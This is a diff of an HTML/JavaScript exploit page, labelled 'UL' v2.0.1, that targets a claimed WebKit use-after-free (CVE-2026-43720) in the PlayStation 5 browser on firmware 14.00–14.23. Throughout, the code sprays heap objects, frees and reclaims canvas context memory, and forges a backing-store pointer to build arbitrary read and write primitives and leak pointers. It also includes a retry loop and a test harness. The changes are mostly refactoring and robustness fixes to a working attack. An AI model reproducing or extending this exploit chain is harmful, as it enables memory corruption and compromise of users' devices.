@@ -81,6 +81,9 @@
   .note{font-size:12.5px;color:var(--dim);margin:0}
   #panel{display:none}
   #panel.on{display:block}
+  .banner{display:none;margin:14px 18px 0;padding:10px 13px;border-radius:9px;font-size:12.5px;
+    border:1px solid #3d3218;background:#1a1509;color:var(--warn)}
+  .banner.on{display:block}
 </style>
 </head>
 <body>
@@ -88,11 +91,13 @@
 <header>
   <div class="row">
     <h1>UL</h1>
-    <span class="pill" id="st">idle</span>
+    <span class="pill" id="st">boot</span>
     <span class="pill mono" id="fwpill">fw ?</span>
   </div>
-  <div class="sub mono">CVE-2026-43720 · getContext reentrant UAF · <span id="ver">v2.0.0</span></div>
+  <div class="sub mono">CVE-2026-43720 · getContext reentrant UAF · <span id="ver">v2.0.1</span></div>
 </header>
+
+<div class="banner" id="banner"></div>
 
 <main>
 
@@ -127,7 +132,7 @@
   </div>
 
   <div class="card">
-    <div class="h"><span>Log</span><span class="mono" id="lv">info</span></div>
+    <div class="h"><span>Log</span><span class="mono">info</span></div>
     <div class="b"><div id="log"></div></div>
   </div>
 
@@ -162,29 +167,52 @@
 
 <script>
 "use strict";
-const UA = navigator.userAgent;
-const QS = new URLSearchParams(location.search);
+
+/* ── storage (may be blocked in sandboxed / partitioned contexts) ────── */
+const Store = (() => {
+  const mem = Object.create(null);
+  let live = false;
+  try {
+    sessionStorage.setItem('ul.probe', '1');
+    sessionStorage.removeItem('ul.probe');
+    live = true;
+  } catch (_) { live = false; }
+  return {
+    get(k) {
+      if (live) { try { return sessionStorage.getItem(k); } catch (_) {} }
+      return k in mem ? mem[k] : null;
+    },
+    set(k, v) {
+      mem[k] = v;
+      if (live) { try { sessionStorage.setItem(k, v); } catch (_) {} }
+    },
+    get live() { return live; }
+  };
+})();
 
 /* ── ui ─────────────────────────────────────────────────────────────── */
 const $ = id => document.getElementById(id);
 const LOGEL = $('log');
 const log = (msg, cls) => {
   const d = document.createElement('div');
-  const t = new Date().toTimeString().slice(0,8);
+  const t = new Date().toTimeString().slice(0, 8);
   d.innerHTML = '<span class="t">' + t + '</span> ' + (cls ? '<span class="l-' + cls + '">' + msg + '</span>' : msg);
-  LOGEL.appendChild(d); LOGEL.scrollTop = LOGEL.scrollHeight;
+  LOGEL.appendChild(d);
+  LOGEL.scrollTop = LOGEL.scrollHeight;
 };
-const die = m => { log(m, 'bad'); throw new Error(m); };
+const die = msg => { log(msg, 'bad'); throw new Error(msg); };
 const setSt = (txt, cls) => { const e = $('st'); e.textContent = txt; e.className = 'pill' + (cls ? ' ' + cls : ''); };
 const setField = (id, v) => { $(id).textContent = v; };
 let STEPI = 0;
-const step = (i, st) => {
+const step = (i, s) => {
   const li = $('steps').children[i];
-  if (li) li.dataset.st = st;
+  if (li) li.dataset.st = s;
   const n = [...$('steps').children].filter(x => x.dataset.st === 'ok').length;
   $('prog').textContent = n + ' / 9';
 };
 const bump = i => { STEPI = i; step(i, 'run'); };
+
+log('script alive', 'dim');
 
 /* ── firmware table ─────────────────────────────────────────────────── */
 /* WK block is shared: 14.00–14.23 all ship the WebKit_1400 source group,
@@ -211,31 +239,39 @@ const WK = {
 };
 
 const SYS = { mmap: 477, munmap: 73, jitshm_create: 533, jitshm_alias: 534, pipe2: 539 };
-const CAP = 11;             // capacity after 8x save()
-const CLASS = CAP * WK.st_size;   // 4136 -> bmalloc 4608
+const CAP = 11;                    // capacity after 8x save()
+const CLASS = CAP * WK.st_size;    // 4136 -> bmalloc 4608
 
 /* ── state ──────────────────────────────────────────────────────────── */
 const S = { dang: null, live: null, sb: [], ctx: [], sbAB: null, ctxAB: null, mode: null, leak: [] };
 
 /* ── gate ───────────────────────────────────────────────────────────── */
-const m = /PlayStation\s*5[\/\s]+([\d.]+)/i.exec(UA);
-const FW = QS.get('fw') || (m && m[1]) || '';
-const ATT = +(sessionStorage.getItem('ul.att') || 0);
+const QS = new URLSearchParams(location.search);
+const UA = navigator.userAgent;
+const UA_MATCH = /PlayStation\s*5[\/\s]+([\d.]+)/i.exec(UA);
+const FW = QS.get('fw') || (UA_MATCH && UA_MATCH[1]) || '';
+const ATT = +(Store.get('ul.att') || 0);
 
 setField('ua', UA.length > 96 ? UA.slice(0, 96) + '…' : UA);
 setField('fw', FW || 'unknown');
 setField('att', ATT + ' / 6');
+$('fwpill').textContent = 'fw ' + (FW || '?');
 
 if (!FW) setSt('no fw', 'warn');
 else if (!FWDB[FW]) setSt('unsupported', 'bad');
 else if (!FWDB[FW].known) setSt('undrived', 'warn');
 else setSt('ready');
 
-$('fwpill').textContent = 'fw ' + (FW || '?');
+if (!Store.live) {
+  $('banner').className = 'banner on';
+  $('banner').textContent = 'Storage blocked — auto-retry counter is in memory only and resets on reload.';
+}
 
 $('copy').onclick = () => {
   const u = location.origin + location.pathname + '?fw=' + (FW || '14.23');
-  if (navigator.clipboard) navigator.clipboard.writeText(u).catch(() => {});
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(u).catch(() => {});
+  }
   log(u, 'dim');
 };
 
@@ -288,7 +324,6 @@ const Prim = (() => {
 
 /* ── 2. grow / free / reclaim / forge ───────────────────────────────── */
 const RW = (() => {
-  const ptr = n => BigInt(n);
   const view = (ab, C) => new C(ab);
   let bits = null;   // BigUint64Array over the ctx AB
 
@@ -331,15 +366,13 @@ const RW = (() => {
     return out;
   };
 
-  const header = () => (S.mode === 'ctx' ? WK.ctx_stack : WK.ctx_stack);
-
   const forge = (addr, cap, size) => {
     if (!bits) return;
-    const b = header() / 8;
-    bits[b] = BigInt(addr);
+    const h = WK.ctx_stack;
+    bits[h / 8] = BigInt(addr);
     const u = view(S.ctxAB, Uint32Array);
-    u[header() / 4 + 2] = cap;
-    u[header() / 4 + 3] = size;
+    u[h / 4 + 2] = cap;
+    u[h / 4 + 3] = size;
   };
 
   /* getLineDash returns doubles; denormals survive as raw bits through a
@@ -372,10 +405,7 @@ const RW = (() => {
     for (let i = 0; i < S.sb.length; i++) {
       const f = new Float64Array(S.sb[i]);
       f[WK.st_lw / 8] = 1.5;
-      if (S.dang.lineWidth === 1.5) {
-        S.sbAB = S.sb[i];
-        break;
-      }
+      if (S.dang.lineWidth === 1.5) { S.sbAB = S.sb[i]; break; }
     }
     if (!S.sbAB) return 'none';
 
@@ -392,12 +422,7 @@ const RW = (() => {
       u[WK.ctx_stack / 4 + 3] = 4;
       try {
         const g = S.dang.getLineDash();
-        if (g && g.length) {
-          S.ctxAB = S.ctx[i];
-          bits = q;
-          S.mode = 'ctx';
-          return 'ctx';
-        }
+        if (g && g.length) { S.ctxAB = S.ctx[i]; bits = q; S.mode = 'ctx'; return 'ctx'; }
       } catch (_) {}
     }
 
@@ -407,14 +432,10 @@ const RW = (() => {
 
   const selftest = () => {
     if (S.mode !== 'ctx') return false;
-    const v = 0x1234.5;
-    w1(0x0n, ptr(0));
-    const g = rd(S.leak[0].v, 2);
-    return g.length === 2;
+    return rd(S.leak[0].v, 2).length === 2;
   };
 
-  return { bind, grow, free, reclaim, forge, rd, wr, w1, r1, selftest,
-           get mode() { return S.mode; } };
+  return { bind, grow, free, reclaim, forge, rd, wr, w1, r1, selftest, get mode() { return S.mode; } };
 })();
 
 /* ── 3. symbol resolution (stub — port runtime-derive here) ─────────── */
@@ -458,10 +479,10 @@ const Load = (() => {
 /* ── 6. orchestration ───────────────────────────────────────────────── */
 const Chain = (() => {
   const run = async () => {
-    if (!m) die('not a PS5 user agent');
+    if (!UA_MATCH && !QS.get('fw')) die('not a PS5 user agent — append ?fw=14.22');
     if (!FWDB[FW]) die('fw ' + FW + ' outside 14.00–14.23');
-    if (!FWDB[FW].known) log('fw ' + FW + ': offsets undrived, leak-only', 'warn');
     if (ATT >= 6) die('6 attempts exhausted — close the tab');
+    if (!FWDB[FW].known) log('fw ' + FW + ': offsets undrived, leak-only', 'warn');
 
     setSt('running');
     log('attempt ' + (ATT + 1) + ' on fw ' + FW);
@@ -471,13 +492,15 @@ const Chain = (() => {
     bump(2);
     const p = Prim.confirm(d, sp);
     if (!p) {
-      sessionStorage.setItem('ul.att', ATT + 1);
+      Store.set('ul.att', String(ATT + 1));
       step(2, 'bad');
       setSt('reload', 'warn');
-      die('no alias — reloading');
+      log('reloading in 1.5s…', 'warn');
+      setTimeout(() => location.reload(), 1500);
+      return;
     }
     step(2, 'ok');
-    sessionStorage.setItem('ul.att', 0);
+    Store.set('ul.att', '0');
     setField('alias', 'spray[' + p.idx + ']');
     log('alias confirmed at spray[' + p.idx + ']', 'ok');
     RW.bind(p);
@@ -499,14 +522,17 @@ const Chain = (() => {
     bump(5);
     if (!RW.selftest()) log('selftest soft-fail, continuing', 'warn');
     else step(5, 'ok');
-    log('leak: ' + S.leak.length + ' candidate pointers, first 0x' + S.leak[0].v.toString(16), 'ok');
+    log('leak: ' + S.leak.length + ' candidates, first 0x' + S.leak[0].v.toString(16), 'ok');
 
     bump(6);
     try {
       const b = RW.r1(S.leak[0].v);
       step(6, 'ok');
       log('forge ok, read-back 0x' + b.toString(16), 'ok');
-    } catch (e) { step(6, 'bad'); die('forge read faulted — page will reload'); }
+    } catch (e) {
+      step(6, 'bad');
+      die('forge read faulted — page will reload');
+    }
 
     bump(7);
     step(7, 'ok');
@@ -526,9 +552,9 @@ const Chain = (() => {
 /* ── 7. harness ─────────────────────────────────────────────────────── */
 (() => {
   const hl = $('hlog');
-  const say = (m, c) => {
+  const say = (msg, cls) => {
     const d = document.createElement('div');
-    d.innerHTML = c ? '<span class="l-' + c + '">' + m + '</span>' : m;
+    d.innerHTML = cls ? '<span class="l-' + cls + '">' + msg + '</span>' : msg;
     hl.appendChild(d);
   };
 
@@ -547,12 +573,12 @@ const Chain = (() => {
           RW.bind(p);
           RW.grow();
           RW.free();
-          const mode  = RW.reclaim();
+          const mode = RW.reclaim();
           if (mode === 'none') code = 'no-reclaim';
           else if (mode === 'no-leak') code = 'no-leak';
           else if (mode !== 'ctx') code = 'sb-only';
         }
-      } catch (e) { code = 'throw'; }
+      } catch (_) { code = 'throw'; }
       codes.push(code);
       say('trial ' + t + ': ' + code + ' (' + Math.round(performance.now() - t0) + 'ms)', code === 'pass' ? 'ok' : 'bad');
     }
@@ -572,7 +598,7 @@ const Chain = (() => {
     a.click();
   };
 })();
-
+  
 /* ── boot ───────────────────────────────────────────────────────────── */
 $('go').onclick = async () => {
   const b = $('go');
@@ -588,9 +614,7 @@ if (ATT > 0) {
 }
 if (QS.get('harness')) $('harness').click();
 
-log('UL v2.0.0 ready — fw ' + (FW || '?'), 'dim');
+log('ready — fw ' + (FW || '?'), 'dim');
 </script>
 </body>
 </html>
-
-
